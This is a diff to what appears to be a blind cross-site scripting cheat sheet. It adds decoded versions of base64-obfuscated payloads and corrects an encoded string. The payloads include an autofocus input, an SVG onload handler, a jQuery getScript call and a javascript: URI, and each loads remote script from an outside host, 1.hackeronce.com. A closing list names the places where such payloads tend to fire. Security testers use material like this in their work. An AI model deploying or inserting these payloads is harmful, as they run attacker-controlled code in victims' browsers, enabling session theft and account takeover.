@@ -9,6 +9,9 @@
 <!-- Input tag with autofocus -->
 '"><input autofocus onfocus="eval(atob(this.id))" id="Y29uc3QgeD1kb2N1bWVudC5jcmVhdGVFbGVtZW50KCdzY3JpcHQnKTt4LnNyYz0naHR0cHM6Ly8xLmhhY2tlcm9uY2UuY29tLz9wPWltZyc7ZG9jdW1lbnQuYm9keS5hcHBlbmRDaGlsZCh4KTs=">
 
+Here's the base64 decoded payload for the above:
+const x=document.createElement('script');x.src='https://1.hackeronce.com/?p=img';document.body.appendChild(x);
+
 <!-- In case jQuery is loaded, we can make use of the getScript method -->
 '"><script>$.getScript("https://1.hackeronce.com/aaaaa")</script>
 
@@ -33,12 +36,11 @@ javascript:eval(atob("Y29uc3QgeD1kb2N1bWVudC5jcmVhdGVFbGVtZW50KCdzY3JpcHQnKTt4Ln
 
 Injecting an external script (bypass)
 
-'"><svg onload="eval(atob(this.id))" id="YaW1wb3J0KCcvLzEuaGFja2Vyb25jZS5jb20vcXVhbHRyaWNzJyk=">
+'"><svg onload="eval(atob(this.id))" id="aW1wb3J0KCcvLzEuaGFja2Vyb25jZS5jb20vcXVhbHRyaWNzJyk=">
 
+Here's the base64 decoded payload for the SVG:
+import('//1.hackeronce.com/qualtrics')
 
-Here's the base64 decoded payload:
-
-const x=document.createElement('script');x.src='https://1.hackeronce.com/gg';document.body.appendChild(x);
 
 HTTP callback
 In some cases, limited HTML is accepted and all other tags are filtered. In that case, we can still try to check if the component is vulnerable to potential blind XSS by injecting an image tag.
@@ -53,5 +55,3 @@ Request headers processed by analytics engines (referrer headers are almost alwa
 Blogs and help documentation
 Generic errors
 Invoices or receipts for orders
-
-
